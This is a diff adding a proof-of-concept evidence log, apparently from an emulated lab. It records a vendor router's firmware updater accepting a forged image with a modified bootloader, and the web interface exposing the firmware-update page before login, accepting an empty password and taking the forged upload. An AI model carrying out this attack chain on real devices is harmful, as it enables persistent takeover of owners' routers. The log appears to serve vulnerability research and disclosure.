@@ -1,0 +1,39 @@
+# ---- vendor CLI updater /usr/sbin/sxfirmparse (the path used by /usr/sbin/self_firmup.sh)
+--- 7. CLI updater, control: badsum.bin (forged image, one data byte changed, sum16 NOT fixed)
+sxfirmparse[4212]: firm data is brocken
+sxfirmparse[4212]: cannot parse data /lab/poc/badsum.bin (-22)
+sxfirmparse exit=1 after 0 s
+ls: /tmp/fw_bad: No such file or directory
+--- 8. CLI updater (the path used by self_firmup.sh): forged.bin
+Machine:SX-ND-7350W6
+Version:9.9.9
+info exit=0
+parse exit=0 after 23 s
+-rw-r--r--    1 root     root        526860 Dec 29 01:04 0:APPSBL
+-rw-r--r--    1 root     root       2490368 Dec 29 01:04 0:WIFIFW
+-rw-r--r--    1 root     root      27656192 Dec 29 01:04 rootfs
+U-Boot B09-19 POC: bootloader modified by forge_vup.py
+
+# ---- LAN side: host driver poc/emu/poc_web.py -> 127.0.0.1:<fwd> -> vendor lighttpd (raw HTTP transcripts in
+        poc/evidence/)
+--- GET /login.htm (vendor login page): HTTP/1.1 200 OK
+--- GET /private/mainte/firm_up_main.htm BEFORE login: HTTP/1.1 200 OK
+--- POST /index.htm  LOGIN_PASSWORD=<empty>: HTTP/1.1 200 OK
+This page use frame.
+--- GET /private/mainte/firm_up_main.htm AFTER login: HTTP/1.1 200 OK
+--- POST /private/mainte/upload_main.htm  fileupload=forged.bin: HTTP/1.1 200 OK
+ &nbsp;&nbsp;Updating the firmware... &nbsp;&nbsp;&nbsp;&nbsp;This product will automatically reboot itself,
+        after completing the update. &nbsp;&nbsp;&nbsp;&nbsp;Please do not turn off this product.
+
+# ---- serial console of the guest reboot (procd shutdown -> /etc/init.d/firmware stop)
+reboot -> procd shutdown -> /etc/init.d/firmware stop
+-rw-r--r--    1 root     www-data    526860 Dec 29 01:04 0:APPSBL
+-rw-r--r--    1 root     www-data   2490368 Dec 29 01:04 0:WIFIFW
+-rw-r--r--    1 root     www-data  27656192 Dec 29 01:04 rootfs
+stop SX-SMP Daemon.
+Updating /tmp/firmware/0:APPSBL to /dev/mtd1
+  ERR: 0:APPSBL: update failed
+Updating /tmp/firmware/rootfs to /dev/mtd3
+  ERR: rootfs: update failed
+Updating /tmp/firmware/0:WIFIFW to /dev/mtd4
+  ERR: 0:WIFIFW: update failed
